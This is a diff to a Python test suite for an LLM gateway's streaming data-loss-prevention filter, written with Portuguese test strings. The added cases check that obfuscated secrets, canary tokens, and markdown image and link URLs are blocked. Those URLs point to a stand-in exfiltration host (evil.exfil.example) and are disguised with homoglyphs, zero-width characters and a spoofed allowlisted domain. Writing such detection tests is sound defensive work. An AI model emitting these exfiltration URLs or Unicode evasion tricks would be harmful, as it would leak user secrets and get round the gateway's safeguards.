@@ -1799,21 +1799,39 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
     exfil_img_url = "https://evil.exfil.example/pixel.png?leak=topsecret"
     exfil_link_url = "https://evil.exfil.example/collect?data=credential"
     allowed_img_url = "https://cdn.arkhe.gov.br/logo.png"
+    obfuscated_secret = "\u0410KI\u200bAIOSFODNN7EXAMPLE"
+    obfuscated_canary = "\u0410RKHE\u2800_CANARY\u3164_SSE_9911"
+    obfuscated_custom_canary = "\uff28\uff2f\uff2e\uff25\uff39\uff30\uff2f\uff34\uff3fSSE\u2060_TOKEN\u00ad_42"
+    obfuscated_exfil_img = "\uff01\uff3bpixel\uff3d\uff08https://\u0435vil\u200b.exfil.example/pixel.png?leak=topsecret\uff09"
+    obfuscated_exfil_link = "[relatorio](https://evil\u2800.exfil.example/collect?data=credential)"
+    spoofed_allowlist_img = "![logo](https://cdn.\u0430rkhe.gov.br/logo.png)"
 
     def handler(request: httpx.Request) -> httpx.Response:
         body = json.loads(request.content.decode("utf-8"))
         if request.url.path == "/v1/chat/completions":
             prompt = body["messages"][0]["content"]
-            if "case:secret" in prompt:
+            if "case:secret_unicode" in prompt:
+                tokens = ["Chave vazada: ", obfuscated_secret, " fim."]
+            elif "case:secret" in prompt:
                 tokens = ["Chave vazada: ", secret_value, " fim."]
+            elif "case:canary_unicode" in prompt:
+                tokens = ["Marcador ", obfuscated_canary, " interno."]
             elif "case:canary" in prompt:
                 tokens = ["Marcador ", canary_value, " interno."]
+            elif "case:custom_canary_unicode" in prompt:
+                tokens = ["Token ", obfuscated_custom_canary, " reservado."]
             elif "case:custom_canary" in prompt:
                 tokens = ["Token ", custom_canary, " reservado."]
+            elif "case:markdown_img_unicode" in prompt:
+                tokens = ["Veja ", obfuscated_exfil_img, "."]
             elif "case:markdown_img" in prompt:
                 tokens = ["Veja ", f"![pixel]({exfil_img_url})", "."]
+            elif "case:markdown_link_unicode" in prompt:
+                tokens = ["Acesse ", obfuscated_exfil_link, "."]
             elif "case:markdown_link" in prompt:
                 tokens = ["Acesse ", f"[relatorio]({exfil_link_url})", "."]
+            elif "case:markdown_spoof_allowlist" in prompt:
+                tokens = ["Logo forjado: ", spoofed_allowlist_img, "."]
             elif "case:allowed_img" in prompt:
                 tokens = ["Logo oficial: ", f"![arkhe]({allowed_img_url})", "."]
             else:
@@ -1866,10 +1884,36 @@ def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
         async with httpx.AsyncClient(transport=transport, base_url="http://gateway.test") as client:
             blocked_cases = [
                 ("case:secret", secret_value, DlpViolationReason.CREDENTIAL_DETECTED),
+                ("case:secret_unicode", obfuscated_secret, DlpViolationReason.CREDENTIAL_DETECTED),
                 ("case:canary", canary_value, DlpViolationReason.CANARY_TOKEN_DETECTED),
+                (
+                    "case:canary_unicode",
+                    obfuscated_canary,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
                 ("case:custom_canary", custom_canary, DlpViolationReason.CANARY_TOKEN_DETECTED),
+                (
+                    "case:custom_canary_unicode",
+                    obfuscated_custom_canary,
+                    DlpViolationReason.CANARY_TOKEN_DETECTED,
+                ),
                 ("case:markdown_img", exfil_img_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+                (
+                    "case:markdown_img_unicode",
+                    obfuscated_exfil_img,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
                 ("case:markdown_link", exfil_link_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+                (
+                    "case:markdown_link_unicode",
+                    obfuscated_exfil_link,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
+                (
+                    "case:markdown_spoof_allowlist",
+                    spoofed_allowlist_img,
+                    DlpViolationReason.MARKDOWN_EXFIL_URL,
+                ),
             ]
 
             for prompt_case, forbidden_payload, expected_reason in blocked_cases:
